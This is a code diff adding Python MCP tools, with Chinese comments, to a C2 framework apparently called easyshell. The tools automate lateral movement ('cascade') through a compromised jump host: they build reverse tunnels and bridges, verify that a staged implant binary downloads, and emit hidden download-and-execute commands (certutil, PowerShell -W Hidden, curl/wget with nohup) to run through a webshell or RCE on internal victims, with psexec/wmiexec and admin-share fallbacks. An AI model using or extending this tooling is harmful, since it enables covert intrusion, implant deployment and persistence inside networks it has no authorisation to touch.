+    return "127.0.0.1"
+
+
+async def _stage_selftest(api, c2_port: str, stage_path: str, arch_seg: str, proxy: str) -> tuple[bool, str]:
+    """本机自检分阶段端点：确认「带 ?proxy= 的载荷」真的能拉到。
+
+    MCP 与 TeamServer 同机（默认部署）时这一步是白送的：能在下发给子机之前，
+    就把「窗口没开 / 路径写错 / 监听器类型不支持代理」全部挡掉，而不是等子机静默失败。
+    """
+    host = _listener_local_host({"ListenAddress": f"0.0.0.0:{c2_port}"}, api)
+    url = f"http://{host}:{c2_port}{stage_path}/{arch_seg}"
+    try:
+        async with httpx.AsyncClient(timeout=60.0, follow_redirects=True) as c:
+            r = await c.get(url, params={"proxy": proxy} if proxy else None)
+    except Exception as e:  # noqa: BLE001
+        return False, f"本机自检失败（{url}）：{e}；若 MCP 不在 TeamServer 本机可忽略这条"
+    body = r.content or b""
+    if r.status_code != 200:
+        snip = body[:160].decode("utf-8", "replace").strip()
+        return False, f"分阶段端点返回 {r.status_code}：{snip or '（空响应）'}（url={url}）"
+    if len(body) < 100_000:
+        return False, f"分阶段端点只回了 {len(body)} bytes，明显不是植入体（url={url}）"
+    head = body[:4]
+    if head[:2] != b"MZ" and head[:4] != b"\x7fELF" and body[0:4] != b"\xcf\xfa\xed\xfe":
+        return False, f"分阶段端点回的不是 PE/ELF（头部 {head!r}，url={url}）"
+    return True, f"本机自检通过：{len(body)} bytes（{url}）"
+
+
+async def _ensure_backward_relay(
+    api, uid: str, deliver_port: int, c2_port: str, c2_host: str, purpose: str
+) -> tuple[bool, str, int]:
+    """在父机上建/复用「反向隧道」：父机 0.0.0.0:<deliver_port> → TeamServer <c2_host>:<c2_port>。
+
+    为什么用 backward 而不是 forward：方向必须由子机发起（它只能到父机），
+    TeamServer 不能主动去连子机网段。
+    """
+    target = f"0.0.0.0:{deliver_port}"
+    local = f"{c2_host}:{c2_port}"
+
+    # 复用：同 uid 下已有 running + 同 target 的 backward 隧道就直接用（避免每次都新开 LISTEN）。
+    lst = await api.get("socks5/list", params={"uid": uid, "page": 1, "page_size": 100})
+    if _ok(lst):
+        rows = (lst.get("data") or {}).get("list") or []
+        for t in rows:
+            if str(t.get("Type", "")).strip().lower() != "backward":
+                continue
+            if str(t.get("TargetAddr", "")).strip() != target:
+                continue
+            if int(t.get("Status") or 0) != 1:
+                continue
+            return True, f"反向中继复用: {target} → {str(t.get('LocalAddr') or local)}", deliver_port
+
+    body = {
+        "uid": uid,
+        "Socks5port": "",
+        "UserName": "",
+        "Password": "",
+        "Type": "backward",
+        "TargetAddr": target,
+        "LocalAddr": local,
+        **_tunnel_remark(purpose),
+    }
+    resp = await api.post("socks5/start", json_body=body)
+    if not _ok(resp):
+        return False, f"建反向中继失败（{target} → {local}）：{_err(resp)}", deliver_port
+    return True, f"反向中继就绪: {target} → {local}", deliver_port
+
+
+async def _wait_cascade_child(api, parent_uid: str, known_uids: set[str], wait_seconds: int) -> str:
+    """投递后等子机自己上线（按 ParentUid 认领新会话）。"""
+    deadline = time.time() + max(0, min(int(wait_seconds or 0), 300))
+    while time.time() < deadline:
+        await asyncio.sleep(2.0)
+        items = await _fetch_clients(api)
+        for c in items:
+            uid = str(c.get("Uid", "")).strip()
+            if uid in known_uids:
+                continue
+            if not _online_flag(c.get("Online", "")):
+                continue
+            puid = str(c.get("ParentUid", "") or "").strip()
+            if puid and puid != parent_uid:
+                continue  # 别的链上来的，不算这条级联的结果
+            return (
+                f"子机已上线: {str(c.get('Computer','?'))} uid={uid[:12]} "
+                f"内网 {c.get('InternalIP','?')} parent={puid[:12] or '（未标注）'}"
+            )
+    return ""
+
+
+@mcp.tool()
+async def easyshell_cascade_plan(
+    parent_uid: str = "",
+    child_host: str = "",
+    os_name: str = "windows",
+    c2_listener: str = "",
+    bridge_port: int = 10800,
+) -> str:
+    """级联上线「先决策、后动手」：只读预检，给出唯一正确路径（不建监听器、不建桥）。
+
+    执棋最容易钻的牛角尖（本工具就是为了掐掉它们）：
+      ❌ 建一条 connect=桥地址 的「承接监听器」，再对它取一键上线命令 ——
+         那个监听器的分阶段端点在它自己的 listen 端口上，桥指过去的是**别的**监听器端口，
+         目标拉到的脚本/PE 与监听器配置对不上，表现为「命令拿到手、子机永远不上线」；
+      ❌ 直接把跳板机 IP 填进 ListenAddress —— 平台侧绑定地址只能填本机网卡；
+      ❌ 子机到不了 TeamServer 时还用 easyshell_oneclick_command / Web 投递 ——
+         那条命令里的 URL 是监听器 ConnectAddress（TeamServer），子机根本拉不到。
+
+    正确形状（本工具会逐条给出来）：
+      父机建级联桥 → 父机开反向隧道把 C2 端口中继到父机网段 →
+      子机从父机拉 /file/<arch>?proxy=<桥地址> → 载荷自带 outboundProxy 上线。
+
+    Args:
+        parent_uid: 跳板机（已控入口机）UID；留空则按 child_host 网段自动挑
+        child_host: 子机 IP（用于挑父机、挑中继网卡、判断要不要级联）
+        os_name: windows | linux | darwin
+        c2_listener: 指定 C2 监听器的 ListenAddress（如 0.0.0.0:8080）；留空自动挑
+        bridge_port: 桥端口（父机侧监听），默认 10800
+    """
+    api = _get_api()
+    lines: list[str] = ["级联上线预检（只读，不动任何配置）", "=" * 46]
+
+    clients = await _fetch_clients(api)
+    online = [c for c in clients if _online_flag(c.get("Online", ""))]
+    if not online:
+        return "\n".join(lines + ["结论: 没有在线会话，先拿到第一台再说 —— 不要建桥/建监听器。"])
+
+    parent: Optional[dict] = None
+    if parent_uid.strip():
+        try:
+            resolved = await _resolve_uid(api, parent_uid.strip())
+        except ValueError as e:
+            return "\n".join(lines + [f"结论: {e}"])
+        for c in clients:
+            if str(c.get("Uid", "")).strip() == resolved:
+                parent = c
+                break
+        if parent is None:
+            return "\n".join(lines + [f"结论: UID {parent_uid} 不在客户端列表里（离线会话不能当跳板）"])
+        if not _online_flag(parent.get("Online", "")):
+            return "\n".join(lines + [f"结论: 父机 {parent_uid[:12]} 离线，换一台在线会话"])
+    else:
+        child = child_host.strip()
+        if child:
+            for c in online:
+                if _same_subnet24(str(c.get("InternalIP", "")), child):
+                    parent = c
+                    break
+        if parent is None:
+            parent = online[0]
+
+    p_uid = str(parent.get("Uid", "")).strip()
+    relay_ip, relay_note = _pick_relay_ip(parent, child_host)
+    lines.append(f"父机: {str(parent.get('Computer','?'))} uid={p_uid[:12]} 内网 {parent.get('InternalIP','?')} 外网 {parent.get('ExternalIP','?')}")
+    lines.append(f"父机网卡: {relay_note}")
+
+    direct_ok = False
+    if child_host.strip():
+        child_ip = child_host.strip()
+        direct_ok = not _is_private_ipv4(child_ip)
+    lines.append(
+        "子机可达性: " + (
+            "看起来是公网地址，可能能直连 TeamServer（仍建议先取一键命令试一次）"
+            if direct_ok else
+            "私网地址 → 走级联；子机到不了 TeamServer 的公网地址"
+        )
+    )
+
+    listeners = await _fetch_listeners(api)
+    chosen, note = _pick_cascade_listener(listeners, c2_listener)
+    if chosen is None:
+        lines += [f"监听器: {note}", "结论: 先建一条 websocket/tcp 监听器（connect 填 TeamServer 自己的地址），再回来预检。"]
+        return "\n".join(lines)
+    l_type = str(chosen.get("Type", "")).strip().lower()
+    l_listen = str(chosen.get("ListenAddress", "")).strip()
+    l_connect = str(chosen.get("ConnectAddress", "")).strip()
+    c2_port = _listener_port_of(chosen)
+    lines.append(f"C2 监听器: {l_type} listen={l_listen} connect={l_connect}" + (f"（{note}）" if note else ""))
+
+    bridge_addr = ""
+    resp = await api.post("client/relay-address", json_body={
+        "uid": p_uid,
+        "listener": l_type,
+        "port": str(int(bridge_port or 10800)),
+        "preview": True,
+        "forceNew": False,
+        **({"ip": relay_ip} if relay_ip else {}),
+    })
+    if _ok(resp):
+        d = resp.get("data") or {}
+        bridge_addr = str(d.get("address") or "")
+        lines.append(f"级联桥（预览）: {bridge_addr or '（服务端未给地址）'} → 复用={d.get('reuse')} 端口={d.get('port')}")
+    else:
+        lines.append(f"级联桥（预览）失败: {_err(resp)}")
+
+    arch_seg = ""
+    try:
+        arch_seg = _stage_arch_segment(os_name, "amd64")
+    except ValueError as e:
+        lines.append(f"架构: {e}")
+
+    lines += [
+        "",
+        "下一步（按顺序，别换路）:",
+        f"  1) easyshell_cascade_deliver(parent_uid='{p_uid[:12]}…', c2_listener='{l_listen}', "
+        f"os_name='{os_name}') —— 一条命令完成：建桥 + 开窗 + 反向中继 + 给出投递命令",
+        "  2) 把返回的投递命令丢到子机的任意命令通道（webshell / RCE / cmd exec）执行",
+        "  3) easyshell_list_clients 复核：出现新会话且 ParentUid=父机 → 级联成功",
+        "",
+        "不要做（都是现场踩过的坑）:",
+        "  - 不要用 easyshell_add_listener 建 connect=桥地址 的「承接监听器」",
+        "  - 子机到不了 TeamServer 时不要用 easyshell_oneclick_command / Web 投递",
+        "  - 不要把跳板机 IP 写进 ListenAddress（那是平台侧绑定地址）",
+        f"  - 需要指定网卡时用 relay_ip；桥端口被占就换端口或让它自动顺延（当前预览: {bridge_addr or '—'}）",
+    ]
+    if arch_seg:
+        lines.append(f"  - 子机分阶段端点会用到 arch 段: {arch_seg}（本工具自动处理）")
+    return "\n".join(lines)
+
+
+async def _cascade_deliver_via_api(
+    api,
+    uid: str,
+    *,
+    c2_listener: str,
+    os_name: str,
+    arch: str,
+    child_host: str,
+    relay_ip: str,
+    bridge_port: int,
+    deliver_port: int,
+    deliver_host: str,
+    duration_seconds: int,
+    force_new_bridge: bool,
+) -> str:
+    """优先走服务端编排 `POST client/cascade/deliver`（控制台「精简级联上线」同一段逻辑）。
+
+    返回格式化后的文案；返回空串表示「服务端没有这个接口」→ 调用方回退到本地编排。
+    其它失败（父机离线/桥建不起来/中继建不起来）直接把原因带回去：服务端算得比本地准。
+    """
+    body = {
+        "uid": uid,
+        "os": os_name,
+        "arch": arch,
+        "listenAddress": str(c2_listener or "").strip(),
+        "relayIp": str(relay_ip or "").strip(),
+        "childHost": str(child_host or "").strip(),
+        "bridgePort": str(bridge_port or ""),
+        "deliverPort": str(deliver_port or ""),
+        "deliverHost": str(deliver_host or "").strip(),
+        "durationSeconds": int(duration_seconds or 0),
+        "forceNew": bool(force_new_bridge),
+    }
+    try:
+        resp = await api.post("client/cascade/deliver", json_body=body, timeout=180)
+    except Exception as e:  # noqa: BLE001
+        logger.info("cascade deliver api unavailable, fallback to local orchestration: %s", e)
+        return ""
+    if not _ok(resp):
+        msg = str(_err(resp) or "")
+        low = msg.lower()
+        # 老服务端没有该路由 → 回退；其余按真实失败返回。
+        if "404" in str(resp.get("status")) or "not found" in low or "unexpected" in low:
+            return ""
+        return f"级联投递失败: {msg}"
+    data = resp.get("data") or {}
+    if not isinstance(data, dict) or not data.get("bridge"):
+        return ""
+    return _fmt_cascade_deliver(data, os_name)
+
+
+def _fmt_cascade_deliver(d: dict, os_name: str) -> str:
+    """把 `client/cascade/deliver` 的返回排版成操作员/执行体看得懂的文案。"""
+    lis = d.get("listener") or {}
+    bridge = d.get("bridge") or {}
+    relay = d.get("relay") or {}
+    stage = d.get("stage") or {}
+    test = d.get("selfTest") or {}
+    cmds = d.get("commands") or {}
+
+    lines = [f"C2 监听器: {lis.get('type')} {lis.get('listen')}（connect={lis.get('connect', '?')}）"]
+    lines.append(
+        f"级联桥{'复用' if bridge.get('reuse') else '新建'}: {bridge.get('address')}（父机侧 LISTEN）"
+    )
+    if stage.get("permanent"):
+        lines.append("分阶段端点: 系统设置已永久开启（无窗口限制）")
+    else:
+        lines.append(
+            f"分阶段端点: 已临时开放（至 {_fmt_until(stage.get('windowUntil') or 0)}，过期重新调用本工具）"
+        )
+    if test.get("skipped"):
+        lines.append("自检: 跳过（selfTest=false）")
+    elif test.get("ok"):
+        lines.append("自检: " + str(test.get("message") or "通过"))
+    else:
+        lines.append("自检未通过: " + str(test.get("message") or ""))
+    lines.append(
+        f"反向中继{'复用' if relay.get('reuse') else '就绪'}: {relay.get('listen')} → {relay.get('local')}"
+    )
+
+    lines += [
+        "",
+        f"投递 URL（子机视角，父机 {relay.get('deliverHost')}）:",
+        f"  {stage.get('url')}",
+    ]
+    osn = str(os_name or "windows").strip().lower()
+    if osn in ("win", "win32"):
+        osn = "windows"
+    if osn == "linux":
+        primary, backup = cmds.get("linux", ""), cmds.get("linuxWget", "")
+    elif osn == "darwin":
+        primary, backup = cmds.get("darwin", ""), cmds.get("generic", "")
+    else:
+        primary, backup = cmds.get("windows", ""), cmds.get("windowsPs", "")
+    lines += [
+        "",
+        f"[{osn}] 在子机的命令通道里执行（webshell / RCE / cmd exec 均可）:",
+        f"  {primary}",
+    ]
+    if backup:
+        lines += ["备用（没有 certutil / curl 时）:", f"  {backup}"]
+    lines += [
+        "",
+        "执行后：子机会先连父机 " + str(bridge.get("address") or "")
+        + "（桥），桥回连 C2；随后 easyshell_list_clients 应出现 ParentUid=父机 的新会话。",
+        "不通时的备选：管理共享（父机 copy \\\\子机\\C$\\… + wmic）、"
+        "easyshell_start_socks5(父机) 后用本机 psexec/wmiexec 经隧道打。",
+    ]
+    return "\n".join(lines)
+
+
+@mcp.tool()
+async def easyshell_cascade_options(parent_uid: str) -> str:
+    """级联投递的可选项（下拉数据源）：中继网卡 / 子机可达的上级 IP / 候选端口 / 可用监听器。
+
+    先调这个再调 cascade_deliver，别凭记忆手填网卡 —— 现场最常见的错就是把「入口网卡」
+    当成子机可达网卡填进去（子机根本连不到），结果建了桥也投递不动。
+
+    Args:
+        parent_uid: 上级主机（已控跳板机）UID，可传前缀
+    """
+    api = _get_api()
+    try:
+        p_uid = await _resolve_uid(api, parent_uid.strip())
+    except ValueError as e:
+        return str(e)
+    if not p_uid:
+        return "parent_uid 不能为空（先 easyshell_list_clients 拿跳板机 uid）"
+    resp = await api.get("client/cascade/options", params={"uid": p_uid})
+    if not _ok(resp):
+        return f"查询失败: {_err(resp)}"
+    d = resp.get("data") or {}
+    if not isinstance(d, dict):
+        return f"查询失败: 返回结构异常 {str(d)[:200]}"
+
+    segs = d.get("relaySegments") or []
+    hosts = d.get("deliverHosts") or []
+    bports = d.get("bridgePorts") or []
+    dports = d.get("deliverPorts") or []
+    listeners = d.get("listeners") or []
+
+    lines = [f"级联投递可选项（上级 {p_uid[:12]}…）", "-" * 46]
+    lines.append("中继网卡（relay_ip）：")
+    if segs:
+        for s in segs:
+            if isinstance(s, dict):
+                lines.append(f"  - {s.get('ip')}（{s.get('source')}）")
+    else:
+        lines.append("  （无：该主机没上报内网/外网 IP，需手动指定）")
+    lines.append("子机可达的上级 IP（deliver_host，留空=桥所在网卡）：")
+    if hosts:
+        for s in hosts:
+            if isinstance(s, dict):
+                lines.append(f"  - {s.get('ip')}（{s.get('source')}）")
+    else:
+        lines.append("  （无）")
+
+    def _ports(rows: list) -> str:
+        out = []
+        for r in rows:
+            if not isinstance(r, dict):
+                continue
+            mark = "已占用" if r.get("used") else "可用"
+            out.append(f"{r.get('port')}({mark})")
+        return "、".join(out) or "—"
+
+    lines.append(f"桥端口（bridge_port）：{_ports(bports)}")
+    lines.append(f"投递中继端口（deliver_port）：{_ports(dports)}")
+    if d.get("defaultBridge") or d.get("defaultDeliver"):
+        lines.append(
+            f"建议默认：bridge_port={d.get('defaultBridge') or '10800'}，"
+            f"deliver_port={d.get('defaultDeliver') or '18080'}"
+        )
+    lines.append("可用 C2 监听器（listenAddress）：")
+    if listeners:
+        for it in listeners:
+            if isinstance(it, dict):
+                lines.append(f"  - {it.get('type')} {it.get('listenAddress')}（connect={it.get('connect')}）")
+    else:
+        lines.append("  （无运行中的 websocket/tcp 监听器：先 easyshell_add_listener）")
+    lines.append("")
+    lines.append("下一步：easyshell_cascade_deliver(parent_uid=…, relay_ip=<上面网卡>, os_name=…)")
+    return "\n".join(lines)
+
+
+@mcp.tool()
+async def easyshell_cascade_deliver(
+    parent_uid: str,
+    c2_listener: str = "",
+    os_name: str = "windows",
+    arch: str = "amd64",
+    child_host: str = "",
+    relay_ip: str = "",
+    bridge_port: int = 10800,
+    deliver_port: int = 18080,
+    deliver_host: str = "",
+    duration_seconds: int = 900,
+    wait_seconds: int = 60,
+    force_new_bridge: bool = False,
+) -> str:
+    """**级联投递（内网横向首选）**：一次调用完成「建桥 → 开窗 → 中继 → 投递命令」。
+
+    返回的命令可以直接在子机的任何命令通道里执行（webshell 命令执行、RCE 回显、
+    cmd /c start …），它会让子机从**父机**拉取带 outboundProxy 的植入体并启动：
+
+        子机 ─H TTP→ 父机:<deliver_port> ─反向隧道→ TeamServer:<C2端口>/file/<arch>?proxy=<桥>
+
+    与 easyshell_oneclick_command 的区别：
+      · 一键命令把 URL 指向监听器 ConnectAddress（TeamServer），内网子机拉不到；
+      · 本工具把 URL 指向**父机**，并把桥地址作为 ?proxy= 让服务端现场生成载荷 ——
+        子机跑起来直接连父机桥，桥再把它桥回 C2（自动落 parent/child）。
+
+    Args:
+        parent_uid: 跳板机（已控入口机）UID（可用前缀）
+        c2_listener: C2 监听器 ListenAddress（如 0.0.0.0:8080）；留空自动挑 websocket/tcp
+        os_name: 子机系统 windows | linux | darwin
+        arch: amd64 | 386 | arm64 | arm | loong64
+        child_host: 子机 IP（用于挑「与子机同 /24」的中继网卡；可留空）
+        relay_ip: 父机中继网卡 IP（多网卡/多网段时必填才准；留空按子机网段自动挑）
+        bridge_port: 桥端口（父机侧监听），默认 10800；被占会自动顺延
+        deliver_port: 投递中继端口（父机侧监听，子机要能访问），默认 18080
+        deliver_host: 子机访问父机用的 IP（留空=桥所在网卡 IP）
+        duration_seconds: 分阶段端点窗口时长，默认 900，上限 3600
+        wait_seconds: 投递后等子机上线的秒数（0=不等）
+        force_new_bridge: True 强制新建桥（默认复用同端口的桥）
+    """
+    api = _get_api()
+    out: list[str] = []
+    try:
+        p_uid = await _op_uid(api, parent_uid.strip())
+    except ValueError as e:
+        return f"父机 UID 解析失败: {e}"
+    if not p_uid:
+        return "parent_uid 不能为空（先 easyshell_list_clients 拿跳板机 uid）"
+
+    clients = await _fetch_clients(api)
+    parent = next((c for c in clients if str(c.get("Uid", "")).strip() == p_uid), None)
+    if parent is None:
+        return f"客户端列表里没有 {p_uid[:12]}…；先 easyshell_list_clients 确认跳板机在线"
+    if not _online_flag(parent.get("Online", "")):
+        return f"父机 {p_uid[:12]}… 当前离线：级联桥建不起来（离线会话不能当跳板）"
+
+    known_uids = {str(c.get("Uid", "")).strip() for c in clients}
+
+    # 优先走服务端编排（与 Web「精简级联上线」同一段逻辑）：建桥/开窗/中继/自检都在一处。
+    # 老服务端没有这个路由时返回空串，回退到下面这套本地编排。
+    api_text = await _cascade_deliver_via_api(
+        api, p_uid,
+        c2_listener=c2_listener,
+        os_name=os_name,
+        arch=arch,
+        child_host=child_host,
+        relay_ip=relay_ip,
+        bridge_port=bridge_port,
+        deliver_port=deliver_port,
+        deliver_host=deliver_host,
+        duration_seconds=duration_seconds,
+        force_new_bridge=force_new_bridge,
+    )
+    if api_text:
+        if wait_seconds and wait_seconds > 0:
+            hit = await _wait_cascade_child(api, p_uid, known_uids, wait_seconds)
+            api_text += "\n\n" + (
+                hit or f"等 {wait_seconds}s 未见新会话：先确认子机能访问父机投递端口，再检查命令回显。"
+            )
+        return api_text
+
+    # ① C2 监听器（必须有分阶段端点）
+    listeners = await _fetch_listeners(api)
+    chosen, note = _pick_cascade_listener(listeners, c2_listener)
+    if chosen is None:
+        return f"找不到可用的 C2 监听器：{note}"
+    l_type = str(chosen.get("Type", "")).strip().lower()
+    l_listen = str(chosen.get("ListenAddress", "")).strip()
+    c2_port = _listener_port_of(chosen)
+    if not c2_port:
+        return f"监听器 {l_listen} 解析不出端口，无法做中继"
+    if chosen.get("Status") != 1:
+        return f"监听器 {l_listen} 处于停止状态：先 easyshell_listener_control('open', '{l_listen}')"
+    out.append(f"C2 监听器: {l_type} {l_listen}（connect={chosen.get('ConnectAddress','?')}）" + (f" | {note}" if note else ""))
+
+    # ② 中继网卡
+    auto_relay, relay_note = _pick_relay_ip(parent, child_host)
+    relay = relay_ip.strip() or auto_relay
+    if not relay:
+        return f"父机没有可用中继 IP：{relay_note}"
+    out.append(relay_note if not relay_ip.strip() else f"中继网卡 {relay}（调用方指定）")
+
+    # ③ 级联桥（父机侧 LISTEN，逐帧加密，桥接回 C2 端口）
+    bridge_addr = ""
+    bridge_note = ""
+    ports = [int(bridge_port or 10800)]
+    if not force_new_bridge:
+        ports += [10800, 11800, 12800, 13800, 18081]
+    seen: set[int] = set()
+    for bp in ports:
+        if bp in seen or bp <= 0 or bp > 65535:
+            continue
+        seen.add(bp)
+        resp = await api.post("client/relay-address", json_body={
+            "uid": p_uid,
+            "listener": l_type,
+            "port": str(bp),
+            "preview": False,
+            "forceNew": bool(force_new_bridge),
+            **({"ip": relay} if relay else {}),
+        })
+        if _ok(resp):
+            d = resp.get("data") or {}
+            bridge_addr = str(d.get("address") or "")
+            if bridge_addr:
+                bridge_note = f"级联桥{'复用' if d.get('reuse') else '新建'}: {bridge_addr}"
+                break
+        else:
+            bridge_note = f"端口 {bp}: {_err(resp)}"
+    if not bridge_addr:
+        return "\n".join(out + [
+            f"级联桥建不起来：{bridge_note}",
+            "处置：换 bridge_port；多网卡时用 relay_ip 指定与子机同段的网卡；"
+            "父机若是轮巡休眠会话先 easyshell_set_sleep 调小或等它回连。",
+        ])
+    out.append(bridge_note)
+
+    # ④ 分阶段端点窗口（子机拉载荷用）
+    out.append(await _stage_window(api, l_listen, duration_seconds))
+
+    # ⑤ 本机自检：确认「带 proxy 的载荷」真的能拉到（挡掉类型不支持/路径错/窗口没开）
+    stage_path = str((await _settings_map(api)).get("one_click_stage_path") or "").strip() or _ONE_CLICK_DEFAULT_PATH
+    if not stage_path.startswith("/"):
+        stage_path = "/" + stage_path
+    try:
+        arch_seg = _stage_arch_segment(os_name, arch)
+    except ValueError as e:
+        return "\n".join(out + [f"架构不支持：{e}"])
+    ok, test_msg = await _stage_selftest(api, c2_port, stage_path, arch_seg, bridge_addr)
+    out.append(("自检: " if ok else "自检未通过: ") + test_msg)
+
+    # ⑥ 反向中继：父机 0.0.0.0:<deliver_port> → TeamServer <c2_host>:<c2_port>
+    c2_local_host = _listener_local_host(chosen, api)
+    relay_ok = False
+    relay_msg = ""
+    used_port = int(deliver_port or 18080)
+    for dp in [used_port] + [p for p in _CASCADE_DELIVER_PORTS if p != used_port]:
+        ok_relay, msg, _ = await _ensure_backward_relay(
+            api, p_uid, dp, c2_port, c2_local_host, f"级联投递中继 → C2:{c2_port}"
+        )
+        if ok_relay:
+            relay_ok, relay_msg, used_port = True, msg, dp
+            break
+        relay_msg = msg
+    out.append(relay_msg)
+    if not relay_ok:
+        out.append("结论：中继没建起来，子机拉不到载荷。检查父机端口是否被占（换 deliver_port）。")
+        return "\n".join(out)
+
+    # ⑦ 投递地址与命令
+    host_for_child = deliver_host.strip() or bridge_addr.split("://")[-1].rsplit(":", 1)[0] or relay
+    stage_url = (
+        f"http://{host_for_child}:{used_port}{stage_path}/{arch_seg}?proxy={bridge_addr}"
+    )
+    osn = str(os_name or "windows").strip().lower()
+    if osn in ("win", "win32"):
+        osn = "windows"
+    remote_name = f"%TEMP%\\es_{used_port}.exe"
+    if osn == "windows":
+        run_cmd = (
+            f'certutil -urlcache -split -f "{stage_url}" "{remote_name}" '
+            f'& start "" "{remote_name}"'
+        )
+        run_cmd_ps = (
+            f'powershell -NoP -W Hidden -C "IWR -UseBasicParsing -Uri \'{stage_url}\' '
+            f'-OutFile $env:TEMP\\es_{used_port}.exe; Start-Process $env:TEMP\\es_{used_port}.exe"'
+        )
+    else:
+        remote_name = f"/tmp/.es_{used_port}"
+        run_cmd = (
+            f"curl -fsSL -m180 '{stage_url}' -o {remote_name} && chmod +x {remote_name} "
+            f"&& nohup {remote_name} >/dev/null 2>&1 &"
+        )
+        run_cmd_ps = f"wget -q -T180 -O {remote_name} '{stage_url}' && chmod +x {remote_name} && {remote_name} &"
+
+    out += [
+        "",
+        f"投递 URL（子机视角，父机 {host_for_child}:{used_port}）:",
+        f"  {stage_url}",
+        "",
+        f"[{osn}] 在子机的命令通道里执行（webshell / RCE / cmd exec 均可）:",
+        f"  {run_cmd}",
+        "备用（没有 certutil / curl 时）:",
+        f"  {run_cmd_ps}",
+        "",
+        "执行后：子机会先连父机 " + bridge_addr + "（桥），桥回连 C2；"
+        "随后 easyshell_list_clients 应出现 ParentUid=父机 的新会话。",
+    ]
+
+    # ⑧ 等上线（可选）
+    if wait_seconds and wait_seconds > 0:
+        hit = await _wait_cascade_child(api, p_uid, known_uids, wait_seconds)
+        out.append(hit or f"等 {wait_seconds}s 未见新会话：先确认子机能访问 {host_for_child}:{used_port}"
+                          f"（父机防火墙/网段），再检查命令是否有回显。")
+
+    out += [
+        "",
+        "投递不通时的备选（按顺序试，别同时上）:",
+        "  1) 管理共享：easyshell_upload_file 传到父机 → 父机 exec `copy /y 本机文件 \\\\子机\\C$\\Windows\\Temp\\x.exe`"
+        " → schtasks/wmic 起进程（需要管理员凭据）",
+        "  2) 隧道作业：easyshell_start_socks5(父机) → 本机工具经代理直连子机（psexec/wmiexec/ssh/scp）",
+        "  3) 兜底 Web 投递：easyshell_start_webdelivery(…, outbound_proxy=桥地址) + 反向隧道把投递端口中继到父机",
+        "",
+        "回收：隧道留在表里便于复投（easyshell_list_tunnels 看）；窗口过期后重新调用本工具即可换新命令。",
+    ]
+    return "\n".join(out)
+
+
+# ============================================================
+# 级联（cascade）专项工具：单步原语 + 端到端自检
+#
+#   easyshell_cascade_plan     —— 只读预检：这条路走不走得通、下一步该调哪个工具
+#   easyshell_cascade_deliver  —— 级联投递一条龙（首选；见上面的长注释）
+#   easyshell_cascade_bridge   —— 只建桥（父机 LISTEN → C2 端口），一般由 deliver 内部调用
+#   easyshell_cascade_verify   —— 建隧道→探测→清理，验收级联链路是否真的通
 #
 # 多级级联做法（每级走同一段逻辑）：
-#   第1级: cascade_bridge(uid=父机) → 得到 tcp://IP:10800
-#   第2级: 用上面的 address 作为 outboundProxy 生成子机；上线后 cascade_bridge(uid=第2级)
-#   第3级: 用第2级返回的 address 生成第3级子机 …… 逐级重复，N 级同理。
+#   第1级: cascade_deliver(parent_uid=入口机) → 拿到投递命令 → 子机上执行 → 上线（parent=入口机）
+#   第2级: cascade_deliver(parent_uid=第1级子机) → 再下一层 …… 逐级重复，N 级同理。
+#   需要「先把客户端文件生成本地」时用 gen_payload(outbound_proxy=桥地址)；
+#   需要手工指定网卡时用 set_relay_ip 或 relay_ip 参数。
 # ============================================================
 
 
